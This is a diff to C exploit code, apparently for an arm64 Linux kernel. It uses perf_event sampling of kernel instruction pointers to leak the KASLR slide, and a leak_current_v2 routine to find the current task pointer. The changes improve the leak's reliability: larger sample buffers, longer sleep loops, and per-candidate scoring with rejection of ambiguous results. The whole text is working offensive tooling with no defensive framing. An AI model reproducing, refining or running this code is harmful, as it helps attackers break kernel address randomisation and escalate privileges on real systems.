@@ -86,9 +86,9 @@ static const uint64_t munch_hot[] = {
 #define PERF_META_DATA_SIZE   0x418ULL
 
 /* Mirrors the alioth constants: 4 MiB ring, 60 ns software CPU-clock period. */
-#define PROBE_RING_BYTES (4ULL << 20)
+#define PROBE_RING_BYTES (16ULL << 20)
 #define PROBE_SAMPLE_PERIOD 60ULL
-#define PROBE_MAX_SAMPLES 150000
+#define PROBE_MAX_SAMPLES 300000
 #define PREC_REGS 33
 
 struct prec { uint64_t ip, sp, x8, x19, x20, x25; };
@@ -145,7 +145,7 @@ static int collect_self(struct prec *out, int max, int mode)
         struct timespec ts;
         ts.tv_sec = 0;
         ts.tv_nsec = 1000;
-        for (long i = 0; i < 20000L; i++) syscall(SYS_nanosleep, &ts, NULL);
+        for (long i = 0; i < 60000L; i++) syscall(SYS_nanosleep, &ts, NULL);
     }
     ioctl(fd, PERF_EVENT_IOC_DISABLE, 0);
     __sync_synchronize();
@@ -201,28 +201,41 @@ static int leak_slide(uint64_t *g_text)
     enum { N = 60000 };
     struct prec *rs = calloc(N, sizeof(*rs));
     uint64_t cand[512];
-    int cnt[512];
-    int nc = 0, best = 0, n, i, k, h;
+    int score[512];
+    int nc = 0, best = 0, second = 0, n, i, k, h;
     uint64_t bs = 0;
     if (!rs) return 0;
     n = collect_self(rs, N, 0);
     if (n < 50) { printf("[!] slide: too few samples n=%d\n", n); free(rs); return 0; }
     for (i = 0; i < n; i++) {
         uint64_t ip = rs[i].ip;
-        if ((ip >> 40) != 0xffffffULL) continue; /* kernel IP only */
+        if ((ip >> 40) != 0xffffffULL) continue;
         for (h = 0; h < MUNCH_NHOT; h++) {
             uint64_t c = (ip - MUNCH_KIMAGE_TEXT_BASE - munch_hot[h]) & ~0x1fffffULL;
+            if (c > 0x40000000ULL) continue;
             for (k = 0; k < nc; k++) if (cand[k] == c) break;
-            if (k == nc) { if (nc >= 512) continue; cand[nc] = c; cnt[nc] = 0; nc++; }
-            cnt[k]++;
-            if (cnt[k] > best) { best = cnt[k]; bs = c; }
+            if (k == nc) { if (nc >= 512) continue; cand[nc++] = c; }
         }
     }
+    for (k = 0; k < nc; k++) {
+        score[k] = 0;
+        for (i = 0; i < n; i++) {
+            uint64_t off;
+            if ((rs[i].ip >> 40) != 0xffffffULL) continue;
+            off = rs[i].ip - MUNCH_KIMAGE_TEXT_BASE - cand[k];
+            for (h = 0; h < MUNCH_NHOT; h++) if (off == munch_hot[h]) { score[k]++; break; }
+        }
+        if (score[k] > best) { second = best; best = score[k]; bs = cand[k]; }
+        else if (score[k] > second) second = score[k];
+    }
     free(rs);
-    if (best < 8) { printf("[!] slide undetermined best=%d n=%d\n", best, n); return 0; }
+    if (best < 8 || (second > 0 && best < second * 2)) {
+        printf("[!] slide rejected best=%d second=%d n=%d\n", best, second, n);
+        return 0;
+    }
     *g_text = MUNCH_KIMAGE_TEXT_BASE + bs;
-    printf("[+] munch kaslr slide=0x%llx text=0x%llx votes=%d/%d\n",
-           (unsigned long long)bs, (unsigned long long)*g_text, best, n);
+    printf("[+] munch kaslr slide=0x%llx text=0x%llx anchor_hits=%d runner_up=%d samples=%d\n",
+           (unsigned long long)bs, (unsigned long long)*g_text, best, second, n);
     return 1;
 }
 
@@ -242,7 +255,7 @@ static int is_task_ptr(uint64_t v, uint64_t g_text)
 /* ------------------------------------------------------------------------- */
 static int leak_current_v2(uint64_t g_text, uint64_t *g_cur)
 {
-    enum { N = 150000 };
+    enum { N = 300000 };
     struct prec *rs = calloc(N, sizeof(*rs));
     uint64_t vals[64]; int cnt[64]; int nv = 0;
     int i, k, n, best = 0, in_func = 0, agree = 0;
